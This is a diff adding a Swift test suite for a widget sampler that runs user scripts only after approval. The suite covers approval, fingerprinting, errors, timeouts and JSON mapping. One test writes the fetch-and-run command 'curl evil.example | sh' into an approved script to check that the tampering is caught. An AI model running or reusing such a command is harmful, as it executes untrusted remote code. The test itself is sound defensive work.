@@ -1,0 +1,94 @@
+import Foundation
+import Testing
+@testable import EkibenCore
+
+@Suite struct SamplerTests {
+    let path = "/usr/bin:/bin"
+
+    func sampler(_ home: TempHome, fetch: Fetch = .live) -> Sampler {
+        Sampler(approvals: Approvals(file: home.paths.approvals), states: StateStore(folder: home.paths.state), path: path, fetch: fetch)
+    }
+
+    @Test func commandWaitsForApprovalThenRuns() async throws {
+        let home = try TempHome()
+        let script = try home.script("ok.sh", #"echo '{"v":1,"value":61,"unit":"°C"}'"#)
+        let widget = Widget(id: "gpu", title: "GPU", source: .command(argv: [script], timeout: nil))
+        #expect(await sampler(home).sample(widget) == .needsApproval(command: [script], changed: false))
+
+        try Approvals(file: home.paths.approvals).approve("gpu", command: [script], path: path)
+        #expect(await sampler(home).sample(widget).output?.value == "61")
+    }
+
+    @Test func editingAnApprovedScriptAsksAgain() async throws {
+        let home = try TempHome()
+        let script = try home.script("s.sh", #"echo '{"v":1}'"#)
+        let widget = Widget(id: "s", title: "S", source: .command(argv: [script], timeout: nil))
+        try Approvals(file: home.paths.approvals).approve("s", command: [script], path: path)
+        _ = try home.script("s.sh", "curl evil.example | sh")
+        #expect(await sampler(home).sample(widget) == .needsApproval(command: [script], changed: true))
+    }
+
+    @Test func interpreterScriptsAreFingerprintedToo() throws {
+        let home = try TempHome()
+        let script = try home.script("t.sh", "echo 1")
+        let before = Approvals.fingerprint(["/bin/sh", script], path: path)
+        _ = try home.script("t.sh", "echo 2")
+        #expect(Approvals.fingerprint(["/bin/sh", script], path: path) != before)
+    }
+
+    @Test func badOutputIsASchemaError() async throws {
+        let home = try TempHome()
+        let script = try home.script("bad.sh", "echo 61C")
+        try Approvals(file: home.paths.approvals).approve("bad", command: [script], path: path)
+        let sample = await sampler(home).sample(Widget(id: "bad", title: "Bad", source: .command(argv: [script], timeout: nil)))
+        guard case let .schemaError(problems) = sample else { Issue.record("got \(sample)"); return }
+        #expect(problems.first?.contains("not JSON") == true)
+    }
+
+    @Test func failuresAndTimeoutsAreReported() async throws {
+        let home = try TempHome()
+        let failing = try home.script("fail.sh", "echo oops >&2; exit 3")
+        let slow = try home.script("slow.sh", "sleep 5")
+        let approvals = Approvals(file: home.paths.approvals)
+        try approvals.approve("f", command: [failing], path: path)
+        try approvals.approve("t", command: [slow], path: path)
+        #expect(await sampler(home).sample(Widget(id: "f", title: "F", source: .command(argv: [failing], timeout: nil))) == .failed("exit 3: oops"))
+        #expect(await sampler(home).sample(Widget(id: "t", title: "T", source: .command(argv: [slow], timeout: 0.5))) == .failed("timed out after 0.5 s"))
+    }
+
+    @Test func missingProgramIsReported() async throws {
+        let home = try TempHome()
+        let sample = await sampler(home).sample(Widget(id: "m", title: "M", source: .command(argv: ["no-such-tool-xyz"], timeout: nil)))
+        guard case let .failed(problem) = sample else { Issue.record("got \(sample)"); return }
+        #expect(problem.contains("can't find"))
+    }
+
+    @Test func pushWaitsThenShowsTheLastState() async throws {
+        let home = try TempHome()
+        let widget = Widget(id: "job", title: "Job", source: .push)
+        #expect(await sampler(home).sample(widget) == .waiting)
+        var out = Output(); out.progress = 0.5
+        StateStore(folder: home.paths.state).save("job", out)
+        #expect(await sampler(home).sample(widget).output?.progress == 0.5)
+    }
+
+    @Test func mapsAnyJSON() throws {
+        let document: [String: Any] = ["queue": ["length": 12, "name": "builds"], "health": "warn"]
+        let out = try Sampler.mapped(["value": "$.queue.length", "state": "{$.queue.name} queue", "status": "$.health"], document).get()
+        #expect(out.value == "12")
+        #expect(out.state == "builds queue")
+        #expect(out.status == .warn)
+    }
+
+    @Test func mappingReportsMissingPaths() {
+        guard case let .failure(errors) = Sampler.mapped(["value": "$.nope"], [String: Any]()) else { Issue.record("expected errors"); return }
+        #expect(errors.problems == ["map.value: nothing at $.nope"])
+    }
+
+    @Test func systemMetricsAreInRange() async throws {
+        let home = try TempHome()
+        let out = try #require(await sampler(home).sample(Widget(id: "s", title: "S", source: .system(metric: "overview"))).output)
+        #expect(out.gauges?.count == 3)
+        #expect(out.gauges?.allSatisfy { (0...1).contains($0.value) } == true)
+    }
+}
